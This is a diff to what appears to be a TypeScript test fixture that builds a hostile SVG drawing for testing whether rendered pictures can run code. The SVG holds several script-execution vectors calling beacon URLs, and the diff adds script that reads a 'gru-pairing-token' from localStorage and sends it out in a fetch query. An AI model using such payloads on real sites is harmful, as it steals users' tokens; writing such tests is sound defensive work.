@@ -128,7 +128,7 @@ export const MOCK_DRAWINGS: Readonly<Record<string, string>> = {
 export function hostileDrawing(base: string): string {
   return `<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" viewBox="0 0 390 200" onload="window.__pictureRan = 'onload'; fetch('${base}/__picture-beacon/onload')">
   <style>@import url("${base}/__picture-beacon/style");</style>
-  <script>window.__pictureRan = 'script'; fetch('${base}/__picture-beacon/script');</script>
+  <script>window.__pictureRan = 'script'; var token; try { token = localStorage.getItem('gru-pairing-token'); } catch (error) { token = 'blocked'; } document.documentElement.setAttribute('data-token', String(token)); fetch('${base}/__picture-beacon/script?token=' + encodeURIComponent(String(token)));</script>
   <image href="${base}/__picture-beacon/image" x="0" y="0" width="10" height="10"/>
   <a xlink:href="javascript:window.__pictureRan='link'"><rect x="0" y="0" width="390" height="200" fill="#ffd54a"/></a>
   <foreignObject x="0" y="0" width="390" height="200"><iframe xmlns="http://www.w3.org/1999/xhtml" src="${base}/__picture-beacon/frame"></iframe></foreignObject>
